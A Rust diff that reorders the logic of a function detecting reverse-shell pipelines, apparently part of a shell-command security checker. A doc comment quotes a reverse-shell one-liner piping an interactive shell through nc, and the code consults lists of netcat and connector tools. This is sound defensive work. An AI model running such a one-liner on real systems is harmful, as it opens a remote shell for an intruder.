@@ -154,32 +154,32 @@ fn shell_uses_socket(bash: &Bash) -> bool {
 /// `cat f | sh -i 2>&1 | nc h 80 > f`: what the peer sends goes back to the
 /// shell through the file (a named pipe) at both ends of the pipeline.
 fn loops_through_connector(pipe: &Pipeline) -> bool {
+    let returns_to_start = pipe
+        .redirects
+        .iter()
+        .filter(|r| matches!(r.op, RedirectOp::Stdout | RedirectOp::StdoutAppend))
+        .filter(|r| !is_descriptor(&r.target))
+        .any(|out| {
+            pipe.commands
+                .iter()
+                .flat_map(Argv::positional)
+                .chain(
+                    pipe.redirects
+                        .iter()
+                        .filter(|r| r.op == RedirectOp::Stdin)
+                        .map(|r| r.target.as_str()),
+                )
+                .any(|word| word == out.target)
+        });
     let mut shell = false;
-    let connected = pipe.commands.iter().any(|cmd| {
-        let argv = unwrap_all_prefix_wrappers(cmd);
-        let head = argv.head_basename();
-        let connects = shell && (NETCATS.contains(&head) || CONNECTORS.contains(&head));
-        shell |= runs_stdin(&argv);
-        connects
-    });
-    connected
-        && pipe
-            .redirects
-            .iter()
-            .filter(|r| matches!(r.op, RedirectOp::Stdout | RedirectOp::StdoutAppend))
-            .filter(|r| !is_descriptor(&r.target))
-            .any(|out| {
-                pipe.commands
-                    .iter()
-                    .flat_map(Argv::positional)
-                    .chain(
-                        pipe.redirects
-                            .iter()
-                            .filter(|r| r.op == RedirectOp::Stdin)
-                            .map(|r| r.target.as_str()),
-                    )
-                    .any(|word| word == out.target)
-            })
+    returns_to_start
+        && pipe.commands.iter().any(|cmd| {
+            let argv = unwrap_all_prefix_wrappers(cmd);
+            let head = argv.head_basename();
+            let connects = shell && (NETCATS.contains(&head) || CONNECTORS.contains(&head));
+            shell |= runs_stdin(&argv);
+            connects
+        })
 }
 
 #[cfg(test)]
